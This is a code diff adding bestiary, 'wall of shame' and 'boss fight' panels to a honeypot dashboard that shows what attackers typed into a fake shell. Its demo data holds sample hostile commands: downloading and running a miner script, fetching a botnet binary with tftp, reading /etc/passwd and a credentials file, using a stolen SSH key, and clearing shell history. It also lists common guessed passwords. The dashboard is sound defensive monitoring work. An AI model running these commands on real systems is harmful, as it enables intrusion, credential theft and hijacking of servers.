@@ -169,6 +169,80 @@ header .wrap{display:flex;flex-wrap:wrap;align-items:center;justify-content:spac
 </section>
 
 <style>
+.rar-common{--r:#8a93a8}.rar-uncommon{--r:#39ff88}.rar-rare{--r:#3aa0ff}.rar-epic{--r:#b46bff}.rar-legendary{--r:#ffb02e}
+.spg{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,180px),1fr));gap:10px;margin-bottom:18px}
+.sp{display:flex;gap:10px;align-items:center;padding:10px;background:#0b0912;border:1px solid var(--line)}
+.sp .hex{flex:none;width:40px;height:40px;font-size:14px;background:var(--r)}
+.sp.off .hex{background:#1c1728;color:var(--dim)}
+.sp.off{opacity:.6}
+.sp b{display:block;font-size:14px;line-height:1.2}
+.sp small{display:block;font-size:12px;color:var(--r)}
+.sp.off small{color:var(--dim)}
+.cards{display:flex;gap:12px;overflow-x:auto;scroll-snap-type:x mandatory;padding-bottom:8px}
+.card{flex:0 0 min(290px,85%);scroll-snap-align:start;background:#0b0912;border:1px solid var(--r);box-shadow:inset 0 0 0 1px #0000,0 0 18px color-mix(in srgb,var(--r) 18%,#0000);padding:14px;display:flex;flex-direction:column;gap:8px}
+.card .top{display:flex;justify-content:space-between;gap:8px;align-items:flex-start}
+.card b{font-size:17px;line-height:1.2}
+.card .tag{flex:none;font-size:12px;color:#07060b;background:var(--r);padding:1px 7px;white-space:nowrap}
+.card .meta{font-size:13px;color:var(--dim)}
+.card .stats{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:6px;text-align:center}
+.card .stats div{background:#100d18;padding:6px 2px;font-size:12px;color:var(--dim)}
+.card .stats strong{display:block;font-size:16px;color:var(--ink)}
+.card code{display:block;font:12px "JetBrains Mono",monospace;color:#9fb3c8;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.card .pw{color:var(--yl)}
+.empty{font-size:14px;color:var(--dim);padding:8px 0}
+</style>
+<section class="wrap" id="bestBox" hidden style="padding-bottom:16px">
+  <div class="box">
+    <div class="sub"><h2>Bestiary <em id="bestCount"></em></h2><span class="small">Every attacker becomes a card. Catch them all.</span></div>
+    <div class="spg" id="speciesGrid"></div>
+    <p class="kind">Latest cards</p>
+    <div class="cards" id="cards"></div>
+  </div>
+</section>
+
+<style>
+.tabs{display:flex;gap:8px;flex-wrap:wrap}
+.tabs button,.dl{margin:0;min-height:40px;padding:6px 14px;font-size:14px;background:#0b0912;color:var(--ink);border:1px solid var(--line);clip-path:none}
+.tabs button[aria-pressed=true]{border-color:var(--cy);color:var(--cy)}
+.dl{background:var(--cy);color:#07060b;border-color:var(--cy)}
+.wall{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,300px),1fr));gap:14px;margin-top:14px}
+.wall .w{background:#0b0912;border:1px solid var(--line);padding:14px}
+.wall h3{margin:0 0 10px;font-size:16px;color:var(--dim);font-weight:600}
+.pwr{display:grid;grid-template-columns:minmax(0,1fr) 40px;gap:8px;align-items:center;margin-bottom:6px;font:13px "JetBrains Mono",monospace}
+.pwr .bar{height:6px;margin:2px 0 0}
+.pwr span:last-child{text-align:right;color:var(--dim)}
+.big{font-size:clamp(28px,4vw,40px);font-weight:700;color:var(--yl);line-height:1.1}
+.quote{font:14px "JetBrains Mono",monospace;color:var(--yl);background:#030207;border-left:3px solid var(--yl);padding:10px 12px;overflow-wrap:anywhere}
+</style>
+<section class="wrap" id="wallBox" hidden style="padding-bottom:16px">
+  <div class="box">
+    <div class="sub"><h2>Wall of <em>shame</em></h2>
+      <div class="tabs"><button type="button" id="wNow" aria-pressed="true">This week</button><button type="button" id="wLast" aria-pressed="false">Last week</button><button type="button" class="dl" id="wImg">Download image</button></div></div>
+    <div class="small" id="wallWeek"></div>
+    <div class="wall" id="wall"></div>
+  </div>
+</section>
+
+<style>
+.boss{display:grid;grid-template-columns:minmax(0,1fr) auto;gap:10px;align-items:center;padding:10px 0;border-top:1px solid var(--line)}
+.boss b{display:block}
+.boss span{font-size:13px;color:var(--dim)}
+.boss button{margin:0;min-height:40px;padding:6px 14px;font-size:14px;background:#0b0912;color:var(--rd);border:1px solid var(--rd);clip-path:none}
+</style>
+<section class="wrap" id="bossBox" hidden style="padding-bottom:16px">
+  <div class="box">
+    <div class="sub"><h2>Boss <em style="color:var(--rd)">fights</em></h2><span class="small">Humans caught typing in the fake shell</span></div>
+    <div id="bosses"></div>
+  </div>
+</section>
+
+<style>
+.credit{max-width:1240px;margin:0 auto 28px;padding:0 16px;font-size:14px;color:var(--dim)}
+.credit a{color:var(--cy)}
+</style>
+<p class="credit" id="credit" hidden>Live from a real server. Every attack shown here hit a trap: nothing real was touched. Built with <a href="https://github.com/canardu1/atlas-ice">ATLAS//ICE</a>.</p>
+
+<style>
 .rk{display:grid;grid-template-columns:56px minmax(0,1fr) auto;gap:12px;align-items:center;padding:9px 0;border-top:1px solid var(--line)}
 .rk span:first-child,.rk span:last-child{font-size:13px;color:var(--dim)}
 .rk b{font-size:17px}
@@ -413,16 +487,83 @@ document.addEventListener('click',e=>{
   savePrefs();drawGame();
 });
 const TQ=[];let tBusy=false;
-const TC={achievement:'var(--yl)',level:'var(--cy)',unlock:'#b46bff',challenge:'#39ff88'};
-const TL={achievement:'Achievement unlocked',level:'Level up',unlock:'New unlock',challenge:'Challenge complete'};
+const TC={achievement:'var(--yl)',level:'var(--cy)',unlock:'#b46bff',challenge:'#39ff88',species:'#ffb02e',boss:'var(--rd)'};
+const TL={achievement:'Achievement unlocked',level:'Level up',unlock:'New unlock',challenge:'Challenge complete',species:'Bestiary',boss:'Alert'};
 const toast=t=>{TQ.push(t);if(!tBusy)nextToast()};
 const nextToast=()=>{
   const t=TQ.shift(),box=$('toast');if(!t){tBusy=false;box.innerHTML='';return}
   tBusy=true;
   box.innerHTML=`<div class="toast" style="--tc:${TC[t.kind]||'var(--yl)'}"><div class="hex">${svg(t.kind==='achievement'?IC.hourglass:t.kind==='level'?IC.first_blood:t.kind==='unlock'?IC.iron_curtain:IC.week_streak)}</div><div><small>${TL[t.kind]||''}</small><b>${esc(t.kind==='challenge'?t.text:t.title)}</b><span>${esc(t.kind==='challenge'?'':t.text)}${t.xp?` · +${it(t.xp)} XP`:''}</span></div></div>`;
-  if(on('alarm')&&t.kind!=='unlock')beep(880,.12,'triangle',.05);
+  if(t.kind==='boss'){beep(220,.3,'sawtooth',.06);setTimeout(()=>beep(180,.4,'sawtooth',.06),320)}
+  else if(on('alarm')&&t.kind!=='unlock')beep(880,.12,'triangle',.05);
   setTimeout(nextToast,5200);
 };
+
+
+/* ---------- bestiary, wall of shame, bosses ---------- */
+let B=null,WALLS=null,BOSSES=[],wallTab='current',PUBLIC=false;
+const ago=t=>{const d=(Date.now()-Date.parse(t))/1e3;return d<90?'just now':d<5400?Math.round(d/60)+' min ago':d<129600?Math.round(d/3600)+' h ago':Math.round(d/86400)+' days ago'};
+const dur=s=>s>=3600?(s/3600).toFixed(1)+' h':Math.round(s/60)+' min';
+const initials=n=>n.split(' ').map(w=>w[0]).join('').slice(0,2);
+const drawBestiary=()=>{
+  if(!B)return;$('bestBox').hidden=false;
+  const found=B.species.filter(x=>x.found).length;
+  $('bestCount').textContent=`${found} of ${B.species.length} species`;
+  $('speciesGrid').innerHTML=B.species.map(x=>x.found
+    ?`<div class="sp rar-${x.rarity}" title="${esc(x.desc)}"><div class="hex">${esc(initials(x.name))}</div><div><b>${esc(x.name)}</b><small>${esc(x.rarity)} · ${it(x.count)} seen</small></div></div>`
+    :`<div class="sp off rar-${x.rarity}"><div class="hex">?</div><div><b>???</b><small>${esc(x.rarity)} · not found yet</small></div></div>`).join('');
+  $('cards').innerHTML=B.cards.length?B.cards.map(c=>`<article class="card rar-${c.rarity}">
+    <div class="top"><b>${esc(c.name)}</b><span class="tag">${esc(c.rarity)}</span></div>
+    <div class="meta">${esc(c.species)} · ${esc(c.country||'Unknown')} · <span class="mono">${esc(c.ip)}</span></div>
+    <div class="stats"><div><strong>${c.tarpitSec?dur(c.tarpitSec):'–'}</strong>in tarpit</div><div><strong>${it(c.logins)}</strong>logins</div><div><strong>${it(c.cmds)}</strong>commands</div></div>
+    ${(c.passwords||[]).slice(0,2).map(p=>`<code class="pw">${esc(p)}</code>`).join('')}
+    ${(c.sample||[]).slice(0,3).map(x=>`<code>$ ${esc(x)}</code>`).join('')}
+    <div class="meta">first seen ${ago(c.first)} · last ${ago(c.last)}</div></article>`).join('')
+    :'<p class="empty">No interesting attackers yet: give the traps a few hours.</p>';
+};
+const drawWall=()=>{
+  if(!WALLS)return;$('wallBox').hidden=false;
+  const w=WALLS[wallTab];
+  $('wNow').setAttribute('aria-pressed',wallTab==='current');$('wLast').setAttribute('aria-pressed',wallTab==='last');
+  $('wLast').hidden=!WALLS.last;
+  if(!w){$('wallWeek').textContent='';$('wall').innerHTML='<p class="empty">Nothing yet.</p>';return}
+  $('wallWeek').textContent=`Week ${w.week} · ${it(w.totalPasswords)} different passwords, ${it(w.totalCommands)} different commands`;
+  const mx=Math.max(1,...w.passwords.map(x=>x.n));
+  $('wall').innerHTML=`
+    <div class="w"><h3>Most tried passwords</h3>${w.passwords.length?w.passwords.map(x=>`<div class="pwr"><div>${esc(x.k)||'(empty)'}<div class="bar" style="--c:var(--rd)"><i style="width:${x.n/mx*100}%"></i></div></div><span>${it(x.n)}</span></div>`).join(''):'<p class="empty">No logins yet.</p>'}</div>
+    <div class="w"><h3>Most patient bot</h3>${w.patient?`<div class="big">${dur(w.patient.sec)}</div><p style="margin:6px 0 0">${esc(w.patient.name)}</p><p class="small" style="margin:2px 0 0">${esc(w.patient.country||'Unknown')} · <span class="mono">${esc(w.patient.ip)}</span></p>`:'<p class="empty">No one yet.</p>'}
+      <h3 style="margin-top:18px">Species of the week</h3>${w.species.map((x,i)=>`<div class="pwr" style="font-family:inherit"><span>${i+1}. ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">–</p>'}</div>
+    <div class="w"><h3>Most creative command</h3>${w.creative?`<div class="quote">$ ${esc(w.creative)}</div>`:'<p class="empty">Nothing creative yet.</p>'}
+      <h3 style="margin-top:18px">Most typed commands</h3>${w.commands.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">$ ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">–</p>'}</div>`;
+};
+$('wNow').addEventListener('click',()=>{wallTab='current';drawWall()});
+$('wLast').addEventListener('click',()=>{wallTab='last';drawWall()});
+$('wImg').addEventListener('click',async()=>{
+  const w=WALLS&&WALLS[wallTab];if(!w)return;
+  try{await document.fonts.ready}catch{}
+  const c=document.createElement('canvas');c.width=1200;c.height=630;const x=c.getContext('2d');
+  const cy=getComputedStyle(document.documentElement).getPropertyValue('--cy').trim()||'#18f0ff';
+  x.fillStyle='#07060b';x.fillRect(0,0,1200,630);
+  for(let y=0;y<630;y+=3){x.fillStyle='rgba(255,255,255,0.025)';x.fillRect(0,y,1200,1)}
+  x.font='700 54px "Chakra Petch",sans-serif';x.fillStyle='#ff2a5f';x.fillText('ATLAS',60,92);const a=x.measureText('ATLAS').width;x.fillStyle=cy;x.fillText('//ICE',60+a,92);
+  x.font='700 44px "Chakra Petch",sans-serif';x.fillStyle='#e9f6ff';x.fillText('Wall of shame',60,160);
+  x.font='500 22px "Chakra Petch",sans-serif';x.fillStyle='#8a93a8';x.fillText(`Week ${w.week} · what bots tried on my honeypot`,60,196);
+  x.font='600 22px "Chakra Petch",sans-serif';x.fillStyle='#8a93a8';x.fillText('Most tried passwords',60,252);
+  x.font='400 24px "JetBrains Mono",monospace';
+  w.passwords.slice(0,6).forEach((p,i)=>{x.fillStyle='#ff2a5f';x.fillText(`${String(i+1).padStart(2)}. ${(p.k||'(empty)').slice(0,22)}`,60,292+i*42);x.fillStyle='#8a93a8';x.fillText(`×${p.n}`,440,292+i*42)});
+  x.font='600 22px "Chakra Petch",sans-serif';x.fillStyle='#8a93a8';x.fillText('Most patient bot',620,252);
+  if(w.patient){x.font='700 64px "Chakra Petch",sans-serif';x.fillStyle='#f6ff3a';x.fillText(dur(w.patient.sec),620,320);x.font='500 22px "Chakra Petch",sans-serif';x.fillStyle='#e9f6ff';x.fillText(`${w.patient.name} · ${w.patient.country||'Unknown'}`.slice(0,46),620,356)}
+  x.font='600 22px "Chakra Petch",sans-serif';x.fillStyle='#8a93a8';x.fillText('Most creative command',620,420);
+  if(w.creative){x.font='400 20px "JetBrains Mono",monospace';x.fillStyle='#f6ff3a';const t=('$ '+w.creative).replace(/https?:\/\/\S+/g,'[link]').replace(/\b(\d{1,3})\.(\d{1,3})\.\d{1,3}\.\d{1,3}\b/g,'$1.$2.x.x');for(let i=0,l=0;i<t.length&&l<3;i+=44,l++)x.fillText(t.slice(i,i+44),620,458+l*30)}
+  x.fillStyle=cy;x.fillRect(60,580,1080,2);x.font='500 20px "Chakra Petch",sans-serif';x.fillStyle='#8a93a8';x.fillText('Every attack hit a trap. Nothing real was touched.',60,612);
+  const aEl=document.createElement('a');aEl.href=c.toDataURL('image/png');aEl.download=`wall-of-shame-${w.week}.png`;document.body.append(aEl);aEl.click();aEl.remove();
+});
+const drawBosses=()=>{
+  if(PUBLIC)return;$('bossBox').hidden=false;
+  $('bosses').innerHTML=BOSSES.length?BOSSES.map((f,i)=>`<div class="boss"><div><b>${esc(f.name||'Human Operator')}</b><span>${esc(f.country||'Unknown')} · <span class="mono">${esc(f.ip)}</span> · ${it(f.cmds.length)} commands in ${dur(f.secs)} · ${ago(f.date)}</span></div><button type="button" data-boss="${i}">Replay</button></div>`).join('')
+    :'<p class="empty">No human has fallen for it yet. Bosses are rare: when one shows up you get an alarm and double XP.</p>';
+};
+document.addEventListener('click',e=>{const b=e.target.closest('[data-boss]');if(!b)return;const f=BOSSES[+b.dataset.boss];if(f){setReplay(f.cmds,f.ip);$('term').scrollIntoView({behavior:'smooth',block:'center'})}});
 
 /* ---------- live o demo ---------- */
 const demo=()=>{
@@ -446,6 +587,19 @@ const demo=()=>{
   const gain=(src,n)=>{const before=G.level;G.xp+=n;G.today[src]=(G.today[src]||0)+n;G.level=lvOf(G.xp);G.levelStart=LS(G.level);G.levelNext=LS(G.level+1);
     G.rank=[...G.ranks].reverse().find(r=>G.level>=r.lv).name;if(before&&G.level>before)toast({kind:'level',title:'Level '+G.level,text:G.rank,xp:0})};
   gain('tarpit',0);drawGame();
+  B={species:[['human','Human Operator','legendary','A real person typing by hand',1],['prompt','Prompt Whisperer','epic','Tried to talk the AI out of its role',0],['eraser','Trace Eraser','rare','Covers its tracks',4],['squatter','Squatter','rare','Wants to move in for good',9],['thief','Credential Thief','rare','Goes straight for passwords and keys',17],['miner','Crypto Miner','uncommon','Wants your CPU for monero',38],['botnet','Botnet Recruiter','uncommon','Signs your server up for a botnet',51],['sleeper','Tarpit Sleeper','uncommon','Waited over an hour for an SSH banner',73],['dropper','Dropper','common','Downloads something and runs it',96],['recon','Recon Drone','common','Checks what it broke into',140],['sprayer','Password Sprayer','common','Tries password after password',0],['knocker','Door Knocker','common','Knocked once and got stuck',612]].map(([id,name,rarity,desc,count])=>({id,name,rarity,desc,count,found:count>0})),
+    cards:[['Grumpy Human Operator #217','Human Operator','legendary','Romania','185.12.x.x',0,1,23,['root / Winter2024!'],['ls -la /srv','cat .bash_history','ssh -i id_rsa backup@10.0.0.4']],
+      ['Hungry Crypto Miner #412','Crypto Miner','uncommon','China','118.40.x.x',0,3,7,['root / 123456'],['nproc','wget http://[link]/xmrig.sh','chmod +x xmrig.sh']],
+      ['Patient Tarpit Sleeper #088','Tarpit Sleeper','uncommon','USA','45.22.x.x',22440,0,0,[],[]],
+      ['Sneaky Credential Thief #730','Credential Thief','rare','Netherlands','80.133.x.x',0,2,5,['admin / admin'],['cat /etc/passwd','cat /srv/invoices/bank_credentials.txt']],
+      ['Rusty Botnet Recruiter #051','Botnet Recruiter','uncommon','Brazil','141.229.x.x',0,1,4,['root / root'],['cd /tmp; tftp -g -r x.arm7','chmod 777 x.arm7']]]
+      .map(([name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample])=>({name,species,rarity,country,ip,tarpitSec,logins,cmds,passwords,sample,first:new Date(now-864e5*3).toISOString(),last:new Date(now-36e5*2).toISOString()}))};
+  WALLS={current:{week:'2026-W50',totalPasswords:1284,totalCommands:377,passwords:[['123456',412],['admin',301],['root',288],['password',190],['12345678',96],['qwerty',71],['raspberry',40],['ubuntu',33]].map(([k,n])=>({k,n})),
+    patient:{name:'Patient Tarpit Sleeper #088',country:'USA',ip:'45.22.x.x',sec:22440},creative:'echo "pls dont delete" > /root/README_IMPORTANT.txt && cat /root/README_IMPORTANT.txt',
+    commands:[['uname -a',181],['nproc',97],['cat /proc/cpuinfo',63],['wget http://[link]/x.sh',41],['history -c',12]].map(([k,n])=>({k,n})),species:[['Door Knocker',210],['Recon Drone',44],['Crypto Miner',12]].map(([k,n])=>({k,n}))},last:null};
+  BOSSES=[{name:'Grumpy Human Operator #217',country:'Romania',ip:'185.12.x.x',secs:1260,date:new Date(now-864e5).toISOString(),cmds:[{cmd:'ls -la',out:'total 32\ndrwx------ 5 root root 4096 .\n-rw-r--r-- 1 root root  220 notes.txt'},{cmd:'cat notes.txt',out:'remember: backup key in /root/.ssh'},{cmd:'ls /root/.ssh',out:'authorized_keys  id_rsa  known_hosts'},{cmd:'ssh -i /root/.ssh/id_rsa backup@10.0.0.4',out:'ssh: connect to host 10.0.0.4 port 22: Connection timed out'}]}];
+  drawBestiary();drawWall();drawBosses();
+
   setTimeout(()=>toast({kind:'achievement',title:'Hourglass',text:'A bot stayed in the tarpit for 6 h 14 min',xp:150}),2500);
 
   const fire=e=>{if(e.stage===1){S.now=Math.min(99,S.now+1);S.seconds+=600+Math.random()*3000;gain('tarpit',Math.random()*40|0)}if(e.stage===2){gain('shell',5);if(/got into/.test(e.msg))S.ai++}if(e.stage===3){S.bans++;S.now=Math.max(0,S.now-1);gain('bans',25)}onEvent(e,true);drawGame()};
@@ -469,11 +623,18 @@ const live=st=>{
   if(S.feed&&S.feed[0])$('last').textContent=S.feed[0].country;
   draw();
   if(st.game){G=st.game;drawGame()}
+  PUBLIC=!!st.public;
+  if(PUBLIC){for(const id of ['unlockRow','demoBox'])$(id).hidden=true;$('credit').hidden=false;$('term').closest('.box').hidden=true;
+    $('note').textContent='A real server, live. Every attack shown here hit a trap.'}
+  B=st.bestiary||null;WALLS=st.walls||null;BOSSES=st.bosses||[];drawBestiary();drawWall();drawBosses();
   setReplay(S.replay,S.replayIp);if(!S.replay||!S.replay.length)play();
   const es=new EventSource('api/events');
   es.addEventListener('ev',m=>{const d=JSON.parse(m.data);Object.assign(S,{now:d.now,seconds:d.seconds,bans:d.bans,ai:d.ai,community:d.community});onEvent(d.ev,true)});
   es.addEventListener('tick',m=>{Object.assign(S,JSON.parse(m.data));draw()});
-  es.addEventListener('game',m=>{G=JSON.parse(m.data);drawGame()});
+  es.addEventListener('game',m=>{G=JSON.parse(m.data);drawGame();if(PUBLIC)$('unlockRow').hidden=true});
+  es.addEventListener('bestiary',m=>{B=JSON.parse(m.data);drawBestiary()});
+  es.addEventListener('wall',m=>{WALLS=JSON.parse(m.data);drawWall()});
+  es.addEventListener('bosses',m=>{BOSSES=JSON.parse(m.data)||[];drawBosses()});
   es.addEventListener('toast',m=>toast(JSON.parse(m.data)));
   es.addEventListener('replay',m=>{const d=JSON.parse(m.data);setReplay(d.replay,d.ip)});
   es.onerror=()=>{$('stat').textContent=`Reconnecting to ${name}…`};
